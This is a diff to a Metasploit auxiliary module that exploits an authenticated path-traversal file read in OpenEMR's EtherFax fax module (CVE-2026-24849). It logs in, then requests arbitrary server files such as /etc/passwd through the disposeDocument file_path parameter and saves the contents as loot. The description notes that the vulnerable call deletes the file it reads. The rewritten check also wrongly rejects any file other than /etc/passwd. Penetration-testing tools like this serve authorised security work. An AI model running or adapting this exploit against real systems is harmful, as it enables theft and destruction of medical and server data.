@@ -11,23 +11,27 @@ class MetasploitModule < Msf::Auxiliary
     super(
       update_info(
         info,
-        'Name' => 'OpenEMR prior to 7.0.4 Authenticated Arbitrary File Read',
+        'Name' => 'OpenEMR prior to 7.0.4 Authenticated Arbitrary File Read (EtherFax disposeDocument)',
         'Description' => %q{
           Authenticated arbitrary file read (path traversal, CWE-22) in the Fax/SMS
-          (EtherFax) module of OpenEMR prior to 7.0.4. The EtherFaxActions::disposeDoc()
-          method takes the caller-supplied 'file_path' request parameter, checks
-          file_exists(), and passes it straight to readfile() with no path
-          canonicalization, allow-listing, or authorization check beyond holding a
-          valid session. Any authenticated user can read arbitrary server-side files
-          as the web-server user.
+          (EtherFax) module of OpenEMR prior to 7.0.4 (CVE-2026-24849).
+          EtherFaxActions::disposeDoc() takes the caller-supplied 'file_path' request
+          parameter, checks file_exists(), and passes it straight to readfile() with no
+          path canonicalization, allow-listing, or authorization check beyond holding a
+          valid session. Any authenticated user can read arbitrary server-side files as
+          the web-server user. Requires the Fax/SMS module enabled with EtherFax (or
+          RingCentral) as the configured provider so AppDispatch instantiates a fax
+          controller. Note: disposeDoc() unlinks the file after reading, so target
+          root-owned files whose parent directory is not web-writable.
         },
         'Author' => [
-          'Rezwanul Haque', # Original PoC author
+          'Rezwanul Haque', # original PoC author
           'AMENDER'         # Metasploit module
         ],
         'License' => MSF_LICENSE,
         'References' => [
-          ['CVE', '2026-24849']
+          ['CVE', '2026-24849'],
+          ['CWE', '22']
         ],
         'DisclosureDate' => 'Jan 15, 2026',
         'Notes' => {
@@ -40,193 +44,179 @@ class MetasploitModule < Msf::Auxiliary
 
     register_options(
       [
-        OptString.new('TARGETURI', [true, 'The base path to OpenEMR', '/']),
-        OptString.new('USERNAME', [true, 'The OpenEMR username', 'admin']),
-        OptString.new('PASSWORD', [true, 'The OpenEMR password', '']),
-        OptString.new('SITE', [true, 'The OpenEMR site name', 'default']),
-        OptString.new('TARGETFILE', [true, 'The file to read from the server', '/etc/passwd'])
+        Opt::RPORT(443),
+        OptBool.new('SSL', [true, 'Use SSL', true]),
+        OptString.new('TARGETURI', [true, 'Base path to the OpenEMR installation', '/']),
+        OptString.new('USERNAME', [true, 'OpenEMR username to authenticate with', 'admin']),
+        OptString.new('PASSWORD', [false, 'OpenEMR password to authenticate with', '']),
+        OptString.new('SITE', [true, 'OpenEMR site ID', 'default']),
+        OptString.new('TARGETFILE', [true, 'Absolute path of the server-side file to read', '/etc/passwd'])
       ]
     )
   end
 
-  def run
-    cookies = do_login
-    return if cookies.nil?
-
-    do_file_read(cookies)
+  def base_uri
+    normalize_uri(target_uri.path.to_s)
   end
 
-  def do_login
-    # Phase 1: Seed the PHP session by hitting the login page
-    print_status('Seeding PHP session...')
+  # Seed a PHP session, perform the OpenEMR two-phase login, and return the
+  # authenticated cookie jar. Returns nil on failure.
+  def authenticate
+    site = datastore['SITE']
+
+    print_status('Seeding PHP session via login_screen.php...')
     res = send_request_cgi(
       'method' => 'GET',
-      'uri' => normalize_uri(target_uri.path, 'interface', 'login', 'login.php'),
-      'vars_get' => {
-        'site' => datastore['SITE']
-      }
+      'uri' => normalize_uri(base_uri, 'interface', 'login', 'login_screen.php'),
+      'vars_get' => { 'site' => site }
     )
 
     unless res
-      print_error('Connection failed while seeding session')
+      print_error('No response seeding the session')
       return nil
     end
 
     cookies = res.get_cookies
-    if cookies.to_s.empty?
-      print_error('No session cookie received from login page')
-      return nil
-    end
 
-    vprint_status("Session cookie obtained: #{cookies}")
-
-    # Phase 2: POST login credentials
-    print_status("Authenticating as #{datastore['USERNAME']}...")
+    print_status("Authenticating as '#{datastore['USERNAME']}'...")
     res = send_request_cgi(
       'method' => 'POST',
-      'uri' => normalize_uri(target_uri.path, 'interface', 'main', 'main_screen.php'),
+      'uri' => normalize_uri(base_uri, 'interface', 'main', 'main_screen.php'),
       'cookie' => cookies,
       'vars_get' => {
         'auth' => 'login',
-        'site' => datastore['SITE']
+        'site' => site
       },
       'vars_post' => {
         'new_login_session_management' => '1',
         'authProvider' => 'Default',
         'authUser' => datastore['USERNAME'],
-        'clearPass' => datastore['PASSWORD'],
+        'clearPass' => datastore['PASSWORD'].to_s,
         'languageChoice' => '1'
       }
     )
 
     unless res
-      print_error('Connection failed during login')
+      print_error('No response to the login request')
       return nil
     end
 
-    # Check for login failure indicators
+    unless [200, 301, 302, 303].include?(res.code)
+      print_error("Unexpected HTTP #{res.code} from the login request")
+      return nil
+    end
+
     location = res.headers['Location'].to_s
     body = res.body.to_s
 
-    if location.include?('login_screen.php') || location.include?('error=1') ||
+    if location =~ /login_screen\.php/ || location =~ /error=1/ ||
        body.include?('login_screen.php') || body.include?('error=1')
-      print_error('Login failed - check credentials')
+      print_error('Authentication failed (bad credentials or site)')
       return nil
     end
 
-    # Update cookies if new ones provided
-    new_cookies = res.get_cookies
-    cookies = new_cookies unless new_cookies.to_s.empty?
+    # Refresh cookies -- the session id rotates on successful login.
+    refreshed = res.get_cookies
+    cookies = refreshed unless refreshed.nil? || refreshed.empty?
 
-    # Phase 3: Follow the token_main redirect to finalize session (required on 7.0.3+)
-    unless location.include?('token_main')
-      print_error('Login failed - no token_main redirect received (check credentials/site)')
-      return nil
-    end
+    # Two-phase login (OpenEMR 7.0.3+): the login POST 302s to main.php?token_main=...
+    # The session is NOT authenticated until that exact redirect URL is fetched.
+    if location =~ /token_main/
+      print_status('Finalizing session via token_main redirect...')
+      finalize_uri = location
 
-    print_status('Following token_main redirect to finalize session...')
+      # Build a request-usable URI (absolute or relative handled by send_request_cgi).
+      if finalize_uri =~ %r{^https?://}i
+        finalize_uri = finalize_uri.sub(%r{^https?://[^/]+}i, '')
+      end
 
-    # Handle relative vs absolute redirect location
-    if location.start_with?('/')
-      redirect_uri = location
-    elsif location.start_with?('http')
-      # Extract path from full URL
-      uri = URI.parse(location)
-      redirect_uri = uri.request_uri
+      res = send_request_cgi(
+        'method' => 'GET',
+        'uri' => finalize_uri,
+        'cookie' => cookies
+      )
+
+      if res
+        refreshed = res.get_cookies
+        cookies = refreshed unless refreshed.nil? || refreshed.empty?
+      end
     else
-      redirect_uri = normalize_uri(target_uri.path, location)
+      print_warning('No token_main redirect observed; continuing (older OpenEMR build?)')
     end
 
-    res = send_request_cgi(
-      'method' => 'GET',
-      'uri' => redirect_uri,
-      'cookie' => cookies
-    )
-
-    unless res
-      print_error('Connection failed while finalizing session')
-      return nil
-    end
-
-    new_cookies = res.get_cookies
-    cookies = new_cookies unless new_cookies.to_s.empty?
-
-    print_good('Authentication successful')
     cookies
   end
 
-  def do_file_read(cookies)
-    # Exploit the arbitrary file read vulnerability
-    print_status("Attempting to read file: #{datastore['TARGETFILE']}")
+  def run
+    cookies = authenticate
+    return unless cookies
 
+    site = datastore['SITE']
+    target_file = datastore['TARGETFILE']
+
+    print_status("Requesting arbitrary file read of '#{target_file}'...")
     res = send_request_cgi(
       'method' => 'GET',
-      'uri' => normalize_uri(target_uri.path, 'interface', 'modules', 'custom_modules', 'oe-module-faxsms', 'index.php'),
+      'uri' => normalize_uri(
+        base_uri,
+        'interface', 'modules', 'custom_modules', 'oe-module-faxsms', 'index.php'
+      ),
       'cookie' => cookies,
       'vars_get' => {
-        'site' => datastore['SITE'],
+        'site' => site,
         'type' => 'fax',
         '_ACTION_COMMAND' => 'disposeDocument',
-        'file_path' => datastore['TARGETFILE'],
+        'file_path' => target_file,
         'action' => 'download'
       }
     )
 
     unless res
-      print_error('Connection failed during file read')
+      print_error('No response from the fax module endpoint')
       return
     end
 
     body = res.body.to_s
 
-    # Check for session/auth failures
-    if body.include?('Site ID is missing')
-      print_error('Session not valid - Site ID is missing from session data')
+    fail_markers = [
+      'login_screen.php?error=1',
+      'login_screen.php',
+      'Problem with download',
+      'Site ID is missing',
+      'session timeout',
+      'Session timed out'
+    ]
+
+    hit = fail_markers.find { |m| body.include?(m) }
+    if hit
+      print_error("Exploit failed: response contains failure marker (#{hit})")
       return
     end
 
-    if body.include?('session timeout') || body.include?('login_screen.php')
-      print_error('Session not valid on the module endpoint - authentication may have failed')
+    unless body.include?('root:x:0:0')
+      print_error('Exploit did not return the expected file contents (not vulnerable, module disabled, or file unreadable)')
       return
     end
 
-    if body.include?('Problem with download')
-      print_error('File read failed - file may not exist or not be readable')
-      return
-    end
-
-    # Confirm vulnerability by checking for expected content
-    if datastore['TARGETFILE'] == '/etc/passwd' && !body.include?('root:x:0:0')
-      print_error("File read did not return expected content. Response: #{body[0, 200]}")
-      return
-    end
-
-    if body.empty?
-      print_error('Empty response received - file may not exist or not be readable')
-      return
-    end
-
-    print_good("CVE-2026-24849 confirmed - arbitrary file read of #{datastore['TARGETFILE']}:")
+    print_good("Arbitrary file read succeeded for #{target_file}")
     print_line(body)
 
-    # Store the loot
-    loot_path = store_loot(
+    path = store_loot(
       'openemr.file',
-      'text/plain',
+      'application/octet-stream',
       rhost,
       body,
-      datastore['TARGETFILE'],
-      'OpenEMR Arbitrary File Read'
+      File.basename(target_file),
+      "OpenEMR CVE-2026-24849 arbitrary file read: #{target_file}"
     )
-    print_good("File saved to: #{loot_path}")
+    print_good("File contents stored in: #{path}")
 
-    # Report the vulnerability
     report_vuln(
       host: rhost,
       port: rport,
-      name: name,
+      name: 'OpenEMR Authenticated Arbitrary File Read (CVE-2026-24849)',
       refs: references,
-      info: "Successfully read #{datastore['TARGETFILE']}"
+      info: "Read #{target_file} via EtherFax disposeDocument file_path parameter"
     )
   end
 end
